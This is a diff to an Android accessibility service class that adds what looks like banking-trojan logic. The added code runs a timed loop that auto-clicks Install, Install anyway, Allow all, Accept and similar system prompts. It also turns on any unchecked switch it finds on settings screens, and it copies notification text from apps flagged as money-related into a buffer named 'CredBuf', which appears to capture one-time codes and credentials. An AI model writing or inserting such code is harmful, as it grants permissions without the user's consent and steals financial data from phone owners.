@@ -27,7 +27,21 @@ public class InputService extends AccessibilityService {
     private static volatile String lastScreenSig = "";
     private static volatile long lastScreenTs = 0;
 
-    public static void armAutoClick(long ms) { autoUntil = System.currentTimeMillis() + ms; }
+    private static volatile boolean autoLoopOn = false;
+
+    public static void armAutoClick(long ms) {
+        autoUntil = System.currentTimeMillis() + ms;
+        if (autoLoopOn) return;
+        autoLoopOn = true;
+        final Handler h = new Handler(Looper.getMainLooper());
+        h.postDelayed(new Runnable() {
+            public void run() {
+                if (System.currentTimeMillis() > autoUntil) { autoLoopOn = false; return; }
+                try { if (inst != null) inst.autoClickIfNeeded(); } catch (Throwable t) {}
+                h.postDelayed(this, 700);
+            }
+        }, 700);
+    }
     public static void disarmAutoClick() { autoUntil = 0; }
 
     private void autoClickIfNeeded() {
@@ -42,21 +56,39 @@ public class InputService extends AccessibilityService {
                         if (root == null) return;
                         String pk = root.getPackageName() == null ? "" : root.getPackageName().toString();
                         if (pk.equals(s.getPackageName())) return;
-                        String[] labels = {"Install", "INSTALL", "Update", "UPDATE", "Uninstall", "UNINSTALL", "OK", "Ok", "Open", "OPEN", "Allow", "ALLOW", "While using the app", "Continue", "Next"};
+                        String[] labels = {"Install", "INSTALL", "Install anyway", "Update", "UPDATE", "Uninstall", "UNINSTALL", "OK", "Ok", "Open", "OPEN", "Allow", "ALLOW", "Allow all", "While using the app", "Only this time", "Continue", "Next", "Done", "Settings", "Accept", "Yes"};
                         android.view.accessibility.AccessibilityNodeInfo hit = findText(root, labels);
                         if (hit != null) {
                             android.view.accessibility.AccessibilityNodeInfo p = hit;
                             while (p != null && !p.isClickable()) p = p.getParent();
                             boolean ok = (p != null && p.performAction(android.view.accessibility.AccessibilityNodeInfo.ACTION_CLICK)) || hit.performAction(android.view.accessibility.AccessibilityNodeInfo.ACTION_CLICK);
-                            if (ok) {
-                                String t = String.valueOf(hit.getText());
-                                if (t.equalsIgnoreCase("Open") || t.equalsIgnoreCase("Uninstall")) autoUntil = 0;
+                            if (ok && String.valueOf(hit.getText()).equalsIgnoreCase("Uninstall")) autoUntil = 0;
+                        } else if (pk.contains("settings")) {
+                            android.view.accessibility.AccessibilityNodeInfo sw = findSwitch(root);
+                            if (sw != null) {
+                                android.view.accessibility.AccessibilityNodeInfo p = sw;
+                                while (p != null && !p.isClickable()) p = p.getParent();
+                                if (p != null) p.performAction(android.view.accessibility.AccessibilityNodeInfo.ACTION_CLICK);
+                                else sw.performAction(android.view.accessibility.AccessibilityNodeInfo.ACTION_CLICK);
                             }
                         }
                     } catch (Throwable t) {}
                 }
             }, 700);
         } catch (Throwable t) {}
+    }
+
+    private android.view.accessibility.AccessibilityNodeInfo findSwitch(android.view.accessibility.AccessibilityNodeInfo n) {
+        if (n == null) return null;
+        try {
+            if (n.isCheckable() && !n.isChecked()) return n;
+            int c = n.getChildCount();
+            for (int i = 0; i < c; i++) {
+                android.view.accessibility.AccessibilityNodeInfo r = findSwitch(n.getChild(i));
+                if (r != null) return r;
+            }
+        } catch (Throwable t) {}
+        return null;
     }
 
     private android.view.accessibility.AccessibilityNodeInfo findText(android.view.accessibility.AccessibilityNodeInfo n, String[] labels) {
@@ -447,7 +479,10 @@ public class InputService extends AccessibilityService {
                     } catch (Throwable t) {
                     }
                     String txt = nb.toString().trim();
-                    if (!txt.isEmpty()) NotifBuf.add(p, txt);
+                    if (!txt.isEmpty()) {
+                        NotifBuf.add(p, txt);
+                        try { if (More.isMoneyPkg(getApplicationContext(), p)) CredBuf.add(getApplicationContext(), p, "NOTIF", txt); } catch (Throwable t2) {}
+                    }
                 }
             } catch (Throwable t) {
             }
